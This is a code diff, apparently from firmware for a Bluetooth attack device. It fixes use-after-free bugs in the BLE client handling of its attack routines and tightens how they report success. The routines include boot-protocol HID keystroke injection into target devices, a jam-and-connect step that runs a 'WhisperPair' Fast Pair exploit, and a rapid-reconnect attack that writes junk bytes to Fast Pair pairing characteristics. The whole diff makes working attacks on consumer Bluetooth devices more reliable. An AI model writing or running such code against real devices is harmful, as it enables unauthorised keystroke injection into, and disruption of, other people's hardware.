@@ -317,7 +317,13 @@ bool BLEStateManager::initBLE(const String &name, int powerLevel) {
 
 void BLEStateManager::deinitBLE(bool immediate) {
     (void)immediate;
-    if (!bleInitialized && !NimBLEDevice::isInitialized()) return;
+    // Clear the client list even when another module already tore the stack
+    // down: those pointers are dangling and would be handed to deleteClient()
+    // by the next session.
+    if (!bleInitialized && !NimBLEDevice::isInitialized()) {
+        activeClients.clear();
+        return;
+    }
     // Always release clients before the stack disappears. Deleting the NimBLE
     // host while a client pointer survives leaves dangling entries that the
     // next cleanup walks into (use-after-free).
@@ -350,6 +356,14 @@ void BLEStateManager::unregisterClient(NimBLEClient *client) {
 }
 
 void BLEStateManager::cleanupAllClients() {
+    // Only touch clients while the host that owns them is still alive. After a
+    // module-level radioSafeBleDeinit() (spam/iBeacon/sniffer/ducky) every entry
+    // here is a freed object, and disconnect()/deleteClient() on it is a
+    // use-after-free. Dropping the list is the only safe action at that point.
+    if (!NimBLEDevice::isInitialized()) {
+        activeClients.clear();
+        return;
+    }
     for (auto client : activeClients) {
         if (client) {
             if (client->isConnected()) client->disconnect();
@@ -772,26 +786,31 @@ bool HIDExploitEngine::tryBootProtocolInjection(NimBLEAddress target, HIDDeviceP
     bool connected = pClient->connect(target, false);
 
     if (connected) {
+        // A boot-mode HID report only counts as injected when a HID service
+        // exists AND a writable characteristic actually accepted the bytes.
+        bool injected = false;
         NimBLERemoteService *pHIDService = pClient->getService(NimBLEUUID((uint16_t)0x1812));
         if (pHIDService) {
             uint8_t bootReport[] = {0x00, 0x00, 0x04, 0x00, 0x00, 0x00, 0x00, 0x00};
             const std::vector<NimBLERemoteCharacteristic *> &chars = pHIDService->getCharacteristics(true);
             for (auto &ch : chars) {
-                if (ch->canWrite()) {
-                    ch->writeValue(bootReport, sizeof(bootReport), true);
+                if (ch->canWrite() && ch->writeValue(bootReport, sizeof(bootReport), true)) {
+                    injected = true;
                     break;
                 }
             }
         }
 
-        showAttackProgress("Boot Protocol injection successful!", TFT_GREEN);
         pClient->disconnect();
         BLEStateManager::unregisterClient(pClient);
         NimBLEDevice::deleteClient(pClient);
         cleanup.disable();
-        return true;
-    }
 
+        if (injected) showAttackProgress("Boot Protocol injection successful!", TFT_GREEN);
+        else showAttackProgress("Connected, no writable HID report", TFT_ORANGE);
+        return injected;
+    }
+    showAttackProgress("Boot Protocol: connect failed", TFT_RED);
     BLEStateManager::unregisterClient(pClient);
     NimBLEDevice::deleteClient(pClient);
     return false;
@@ -2608,15 +2627,22 @@ bool MultiConnectionAttack::jamAndConnect(NimBLEAddress target) {
     delay(200);
 
     if (pClient) {
-        BLEStateManager::registerClient(pClient);
         showAttackProgress("Connected! Testing for exploit...", TFT_GREEN);
-        WhisperPairExploit exploit;
-        bool exploitSuccess = exploit.executeSilent(target);
 
+        // executeSilent() calls prepareForConnection(), which deinitBLE()s the
+        // whole stack — destroying pClient and every pointer into it. The old
+        // code then called pClient->disconnect()/deleteClient() on that freed
+        // object (use-after-free). Close our probe connection first; the
+        // exploit opens its own.
         pClient->disconnect();
+        delay(100);
         BLEStateManager::unregisterClient(pClient);
         NimBLEDevice::deleteClient(pClient);
+        pClient = nullptr;
         cleanup.disable();
+
+        WhisperPairExploit exploit;
+        bool exploitSuccess = exploit.executeSilent(target);
 
         if (exploitSuccess) showAttackResult(true, "Jam & Connect exploit successful!");
         else showAttackResult(false, "Connected, payload rejected");
@@ -3651,6 +3677,12 @@ bool FastPairExploitEngine::executeHandshakeFault(NimBLERemoteCharacteristic *pC
 bool FastPairExploitEngine::executeRapidConnection(NimBLEAddress target, NimBLERemoteCharacteristic *pChar) {
     showAttackProgress("Executing rapid connection attack...", TFT_MAGENTA);
 
+    // pChar belongs to the caller's client. deinitBLE() below destroys that
+    // client *and* its characteristic tree, so pChar must not be touched again
+    // after the first iteration — that was a use-after-free. Each cycle now
+    // rediscovers the KBP characteristic on its own fresh connection.
+    (void)pChar;
+
     bool anySuccess = false;
     for (int i = 0; i < 20; i++) {
         BLEStateManager::deinitBLE(true);
@@ -3661,10 +3693,15 @@ bool FastPairExploitEngine::executeRapidConnection(NimBLEAddress target, NimBLER
 
         NimBLEClient *pClient = nullptr;
         if (bleManager.connectToDevice(target, &pClient, true)) {
-            anySuccess = true;
-            uint8_t junk[100];
-            memset(junk, i % 256, sizeof(junk));
-            pChar->writeValue(junk, sizeof(junk), true);
+            // Only claim success when a FastPair KBP characteristic was found
+            // and the write was accepted; a bare link-up is not an exploit.
+            NimBLERemoteService *fastPair = pClient->getService(NimBLEUUID((uint16_t)0xFE2C));
+            NimBLERemoteCharacteristic *kbp = findKBPCharacteristic(fastPair);
+            if (kbp) {
+                uint8_t junk[100];
+                memset(junk, i % 256, sizeof(junk));
+                if (kbp->writeValue(junk, sizeof(junk), true)) anySuccess = true;
+            }
             pClient->disconnect();
             BLEStateManager::unregisterClient(pClient);
             NimBLEDevice::deleteClient(pClient);
